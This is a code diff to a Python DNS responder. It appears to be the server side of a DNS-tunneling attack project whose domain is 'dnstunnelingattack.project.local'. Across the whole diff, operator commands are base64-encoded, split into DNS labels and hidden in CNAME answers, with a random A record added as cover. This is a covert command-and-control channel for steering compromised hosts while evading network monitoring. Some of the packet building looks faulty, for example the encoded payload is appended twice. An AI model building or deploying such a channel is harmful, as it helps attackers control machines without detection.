@@ -1,4 +1,5 @@
-from base64 import b64decode
+from base64 import b64decode, b64encode
+from os import urandom
 
 class DNSQuery:
     
@@ -19,7 +20,7 @@ class DNSQuery:
     query_size = 4
     query_elements_size = [2, 2]
     
-    tt1 = b'\x00\x00\x00\x3c'
+    ttl = b'\x00\x00\x00\x3c'
     
     def __init__(self, content : bytes) -> None:
         headers = content[:DNSQuery.headers_size]
@@ -67,7 +68,7 @@ class DNSQuery:
         response = self.transaction_id
         response += b'\x81\x80'
         response += self.question_count
-        response += b'\x00\x01'
+        response += b'\x00\x02'
         response += self.authority_record_count
         response += self.additional_record_count
         for part in self.query_name.split('.'):
@@ -80,12 +81,28 @@ class DNSQuery:
         response += self.query_type
         response += self.query_class
         response += b'\xc0\x0c'
+        response += b'\x00\x05'
+        response += b'\x00\x01'
+        response += DNSQuery.ttl
+        command = b64encode(command.decode().strip('\n').encode())
+        to_send = b''
+        for i in range(0, len(command), 62):
+            block = command[i : i + 62]
+            l = hex(len(block))[2:]
+            if len(l) == 1:
+                l = '0' + l
+            to_send += bytes.fromhex(l)
+            to_send += block
+        to_send += b'\x12dnstunnelingattack\x07project\x05local\x00'
+        l = bytes.fromhex(hex(len(to_send))[2:])
+        if len(l) < 2:
+            response += b'\x00'
+        response += l
+        response += to_send
+        response += to_send
         response += self.query_type
         response += self.query_class
-        response += DNSQuery.tt1
+        response += DNSQuery.ttl
         response += b'\x00\x04'
-        command = command.decode().strip('\n').encode()
-        assert len(command) <= 4
-        while len(command) != 4:
-            command += b'\x00'
-        return response + command
+        response += urandom(4)
+        return response
